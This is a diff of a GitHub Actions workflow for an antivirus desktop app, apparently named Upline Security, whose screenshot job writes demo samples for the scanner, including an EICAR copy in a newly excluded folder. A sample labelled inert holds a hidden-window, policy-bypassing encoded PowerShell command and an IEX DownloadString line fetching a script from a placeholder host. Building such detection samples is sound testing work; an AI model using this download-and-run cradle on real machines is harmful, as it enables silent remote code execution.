@@ -76,13 +76,16 @@ jobs:
           $cradle = "# Echantillon de test UPLINE (inerte)`npowershell.exe -NoProfile -WindowStyle Hidden -ExecutionPolicy Bypass -EncodedCommand VABlAHMAdAAgAFUAUABMAEkATgBFACAAaQBuAGUAcgB0AGUAIAB1AG4AaQBxAHUAZQBtAGUAbgB0ACAAcABvAHUAcgAgAGwAZQBzACAAdABlAHMAdABzAA==`n`$p = [Text.Encoding]::Unicode.GetString([Convert]::FromBase64String(`$payload))`nIEX (New-Object Net.WebClient).DownloadString('http://example.invalid/a.ps1')`n"
           [IO.File]::WriteAllText((Join-Path $demo 'chargeur.ps1'), $cradle)
           'UPLINE SECURITY - fichier sain.' | Set-Content (Join-Path $demo 'lisez-moi.txt')
-          Get-ChildItem $demo | Format-Table Name, Length
+          # Sous-dossier exclu pendant la démonstration : sa copie EICAR ne doit pas être analysée.
+          New-Item -ItemType Directory -Force (Join-Path $demo 'exclu') | Out-Null
+          [IO.File]::WriteAllText((Join-Path $demo 'exclu\eicar-copie.com'), $eicar, [Text.Encoding]::ASCII)
+          Get-ChildItem $demo -Recurse | Format-Table FullName, Length
           $p = Start-Process -FilePath ./artifacts/Desktop/Upline.Security.Desktop.exe -ArgumentList @('--capture-screenshots', $out, '--lang', 'fr', '--demo-update', (Resolve-Path 'samples/update-feed').Path, '--demo-scan', $demo) -PassThru
           if (-not $p.WaitForExit(300000)) { $p.Kill(); throw 'Capture timeout' }
           Get-Content (Join-Path $out 'capture.log')
           $count = (Get-ChildItem $out -Filter *.png).Count
           "$count screenshots"
-          if ($count -lt 28) { throw 'Missing screenshots' }
+          if ($count -lt 36) { throw 'Missing screenshots' }
 
       - name: Restart service (stop / start)
         shell: pwsh
